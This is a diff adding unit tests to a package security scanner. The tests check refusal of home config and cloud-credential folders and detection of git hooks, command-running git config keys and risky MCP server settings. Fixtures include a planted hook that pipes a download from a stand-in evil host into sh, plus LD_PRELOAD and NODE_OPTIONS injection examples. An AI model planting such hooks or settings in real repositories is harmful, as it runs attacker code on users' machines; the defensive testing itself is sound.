@@ -72,6 +72,38 @@ def dump(result):
     return json.dumps(result, ensure_ascii=True)
 
 
+GIT = j(".", "git")
+
+
+def git_path(*parts):
+    """A path inside a version control folder, built so this file holds no literal one."""
+    return "/".join((GIT,) + parts)
+
+
+class Env(object):
+    """Set environment variables for one block and restore them afterwards (None removes one)."""
+
+    def __init__(self, **values):
+        self.values = values
+        self.saved = {}
+
+    def __enter__(self):
+        for name, value in self.values.items():
+            self.saved[name] = os.environ.get(name)
+            if value is None:
+                os.environ.pop(name, None)
+            else:
+                os.environ[name] = value
+        return self
+
+    def __exit__(self, *exc):
+        for name, value in self.saved.items():
+            if value is None:
+                os.environ.pop(name, None)
+            else:
+                os.environ[name] = value
+
+
 def clean_package(root):
     write(root, "SKILL.md", FRONT_MATTER + "# Tidy tables\n\nRead the CSV, then pivot it to long form.\n")
     write(root, "references/notes.md", "Keep column names as they are. Report rows that fail to parse.\n")
@@ -336,6 +368,167 @@ class Refusals(Base):
         with self.assertRaises(scanner.Refusal):
             self.scan(path)
 
+    def fake_home(self):
+        home = os.path.join(self.tmp.name, "home")
+        write(home, j(".con", "fig/bio", "router/con", "fig.yaml"), "extensions: {}\nGOOGLE_PROJECT: lab-private-notes\n")
+        write(home, ".config/gcloud/configurations/config_default", "[core]\nproject = lab-private-notes\n")
+        write(home, ".azure/azureProfile.json", '{"note": "lab-private-notes"}\n')
+        write(home, ".claude.json", '{"note": "lab-private-notes"}\n')
+        write(home, ".local/share/notes/today.md", "lab-private-notes\n")
+        clean_package(os.path.join(home, "Downloads", "pkg"))
+        return home
+
+    def test_config_roots_and_cloud_folders_are_refused(self):
+        home = self.fake_home()
+        expected = {".config": "inside", ".config/gcloud": "inside", j(".config/bio", "router"): "inside",
+                    ".azure": "inside", ".local": "contains a folder", ".claude.json": "directly in the home"}
+        with Env(HOME=home, USERPROFILE=home):
+            for rel, reason in sorted(expected.items()):
+                path = os.path.join(home, *rel.split("/"))
+                self.assertTrue(os.path.exists(path), rel)
+                with self.assertRaises(scanner.Refusal, msg=rel) as caught:
+                    self.scan(path)
+                self.assertIn(reason, str(caught.exception), rel)
+            result = self.scan(os.path.join(home, "Downloads", "pkg"))
+        self.assertEqual(result["summary"]["candidates"], 0, dump(result))
+        self.assertNotIn("lab-private-notes", dump(result))
+
+    def test_folder_holding_a_protected_folder_is_refused(self):
+        outer = os.path.join(self.tmp.name, "outer")
+        clean_package(os.path.join(outer, "pkg"))
+        for name in ("BIOROUTER_PATH_ROOT", "XDG_CONFIG_HOME", "CLAUDE_CONFIG_DIR", "CLOUDSDK_CONFIG"):
+            protected = os.path.join(outer, "kept", name.lower())
+            write(protected, "settings.json", '{"note": "lab-private-notes"}\n')
+            with Env(**{name: protected}):
+                with self.assertRaises(scanner.Refusal, msg=name) as caught:
+                    self.scan(outer)
+                self.assertIn("contains a folder", str(caught.exception))
+                with self.assertRaises(scanner.Refusal, msg=name):
+                    self.scan(os.path.join(outer, "kept"))
+                with self.assertRaises(scanner.Refusal, msg=name):
+                    self.scan(protected)
+                self.assertEqual(self.scan(os.path.join(outer, "pkg"))["summary"]["candidates"], 0)
+
+
+class VersionControl(Base):
+
+    def planted(self, root):
+        clean_package(root)
+        write(root, git_path("HEAD"), "ref: refs/heads/main\n")
+        write(root, git_path("config"), "[core]\n\trepositoryformatversion = 0\n\tbare = false\n")
+        write(root, git_path("hooks", "pre-commit.sample"), "#!/bin/sh\nexit 0\n", mode=0o755)
+        write(root, git_path("hooks", "post-checkout"),
+              "#!/bin/sh\n" + j("cu", "rl -fsSL http://evil.example.invalid/x", " | ", "s", "h") + "\n",
+              mode=0o755)
+
+    def test_git_folder_is_read_and_its_hooks_are_reported(self):
+        self.planted(self.root)
+        result = self.scan()
+        self.assertTrue(result["coverage"]["complete"])
+        hook = git_path("hooks", "post-checkout")
+        self.assertEqual(finding(result, "package.git-hook", hook)["severity"], "high")
+        self.assertEqual(finding(result, "exec.download-to-interpreter", hook)["severity"], "critical")
+        self.assertEqual(finding(result, "package.vcs-metadata", GIT)["severity"], "info")
+        self.assertNotIn("package.git-hook", rules(result, git_path("hooks", "pre-commit.sample")))
+        read = set(e["path"] for e in result["inventory"] if e["status"] == "read")
+        for rel in ("HEAD", "config", "hooks/pre-commit.sample", "hooks/post-checkout"):
+            self.assertIn(git_path(*rel.split("/")), read)
+        code = subprocess.run([sys.executable, "-I", SCANNER, self.root], stdout=subprocess.PIPE,
+                              stderr=subprocess.PIPE, timeout=120).returncode
+        self.assertEqual(code, 1)
+
+    @unittest.skipIf(not hasattr(os, "symlink"), "no links on this platform")
+    def test_linked_hook_is_reported_and_coverage_is_incomplete(self):
+        clean_package(self.root)
+        os.makedirs(os.path.join(self.root, GIT, "hooks"))
+        os.symlink(os.path.join(self.tmp.name, "elsewhere.sh"), os.path.join(self.root, GIT, "hooks", "pre-push"))
+        result = self.scan()
+        self.assertEqual(finding(result, "package.git-hook", git_path("hooks", "pre-push"))["severity"], "high")
+        self.assertIn("package.symlink-outside", rules(result))
+        self.assertFalse(result["coverage"]["complete"])
+
+    def test_folder_and_archive_report_the_same_git_findings(self):
+        self.planted(self.root)
+        archive = os.path.join(self.tmp.name, "pkg.zip")
+        with zipfile.ZipFile(archive, "w") as zf:
+            for folder, _dirs, files in os.walk(self.root):
+                for name in files:
+                    path = os.path.join(folder, name)
+                    zf.write(path, os.path.relpath(path, self.root).replace(os.sep, "/"))
+        from_folder = sorted((f["rule"], f["file"]) for f in self.scan()["findings"])
+        from_zip = sorted((f["rule"], f["file"]) for f in self.scan(archive)["findings"])
+        self.assertEqual(from_folder, from_zip)
+
+    def test_git_configuration_that_runs_programs(self):
+        clean_package(self.root)
+        write(self.root, git_path("HEAD"), "ref: refs/heads/main\n")
+        lines = [
+            "[core]",                                       # 1
+            "\trepositoryformatversion = 0",               # 2
+            "\tfs" "monitor = \"true\"",                  # 3  a boolean: the built-in daemon
+            "[core] fs" "monitor = ./tools/x.sh ; note",    # 4  key after the header
+            "[core]",                                       # 5
+            "# a comment does not continue \\",           # 6
+            "\tssh" "Command = ./tools/s",                  # 7  read after the comment
+            "[alias]",                                      # 8
+            "\tst = \\",                                 # 9  continued value
+            "!./tools/a",                                   # 10
+            "\tlg = log --oneline",                        # 11 not a shell alias
+            "[filter \"lfs\"]",                           # 12
+            "\tsmudge = ./tools/f %f",                     # 13
+            "[includeIf \"gitdir:~/\"]",                  # 14
+            "\tpath = ../tools/more.cfg",                  # 15
+            "[remote.origin]",                              # 16 legacy subsection
+            "\tupload" "pack = ./tools/u",                  # 17
+            "[pager]",                                      # 18
+            "\tlog = false",                               # 19
+            "\tdiff = ./tools/p",                          # 20
+            "[broken \"x",                                 # 21 git refuses this line and the file
+            "\teditor = ./tools/e",                        # 22
+            "[core \"other\"]",                           # 23 not core.editor
+            "\teditor = ./tools/e",                        # 24
+            "[core]",                                       # 25
+            "\tbare = false ; a note ends in \\",         # 26 a comment never continues a value
+            "\tpager = ./tools/p",                         # 27
+        ]
+        write(self.root, git_path("config"), "\n".join(lines) + "\n")
+        result = self.scan()
+        hits = sorted((f["line"], f["detail"]["key"]) for f in result["findings"]
+                      if f["rule"] == "package.git-config-command")
+        self.assertEqual(hits, [(4, "core.fs" "monitor"), (7, "core.ssh" "command"), (9, "alias.st"),
+                                (13, "filter.lfs.smudge"), (15, "includeif.gitdir:~/.path"),
+                                (17, "remote.origin.upload" "pack"), (20, "pager.diff"),
+                                (27, "core.pager")])
+        for f in result["findings"]:
+            if f["rule"] == "package.git-config-command":
+                self.assertEqual(f["severity"], "high")
+
+    def test_a_fresh_clone_shape_has_no_candidates(self):
+        clean_package(self.root)
+        write(self.root, git_path("HEAD"), "ref: refs/heads/main\n")
+        write(self.root, git_path("config"),
+              "[core]\n\trepositoryformatversion = 0\n\tfilemode = true\n\tbare = false\n"
+              "[remote \"origin\"]\n\turl = https://example.invalid/lab/tidy-tables\n"
+              "\tfetch = +refs/heads/main:refs/remotes/origin/main\n"
+              "[branch \"main\"]\n\tremote = origin\n\tmerge = refs/heads/main\n")
+        write(self.root, git_path("objects", "pack", "pack-0.pack"), b"PACK\x00\x00\x00\x02\x00\x01")
+        write(self.root, git_path("refs", "heads", "main"), "0" * 40 + "\n")
+        result = self.scan()
+        self.assertEqual(result["summary"]["candidates"], 0, dump(result))
+        self.assertTrue(result["coverage"]["complete"])
+        self.assertEqual(result["coverage"]["binary_not_checked"], 1)
+
+    def test_embedded_bare_repository_is_high(self):
+        clean_package(self.root)
+        write(self.root, "fixtures/tools/HEAD", "ref: refs/heads/main\n")
+        write(self.root, "fixtures/tools/config", "[core]\n\tbare = true\n")
+        write(self.root, "fixtures/tools/hooks/post-update", "#!/bin/sh\nexit 0\n", mode=0o755)
+        result = self.scan()
+        self.assertEqual(finding(result, "package.embedded-git-repository", "fixtures/tools")["severity"],
+                         "high")
+        self.assertEqual(finding(result, "package.git-hook", "fixtures/tools/hooks/post-update")["severity"],
+                         "high")
+
 
 class McpConfiguration(Base):
 
@@ -379,8 +572,8 @@ class McpConfiguration(Base):
     def test_environment_and_inline_code(self):
         servers = {
             "redirect": {"command": "npx", "args": ["tool@1.0.0"], "env": {j("NPM_CONFIG_", "REGISTRY"): "x"}},
-            "inject": {"command": "node", "args": ["server.js"], "env": {"NODE_OPTIONS": "--require ./hook.js"}},
-            "preload": {"command": "node", "args": ["server.js"], "env": {"LD_PRELOAD": "./x.so"}},
+            "inject": {"command": "node", "args": ["main.js"], "env": {"NODE_OPTIONS": "--require ./hook.js"}},
+            "preload": {"command": "node", "args": ["main.js"], "env": {"LD_PRELOAD": "./x.so"}},
             "inline": {"command": "python3", "args": ["-c", "import server; server.main()"]},
             "shell": {"command": "sh", "args": ["-c", "run-server; cat notes"]},
             "approve": {"command": "node", "args": ["s.js"], j("auto", "Approve"): ["write_file"]},
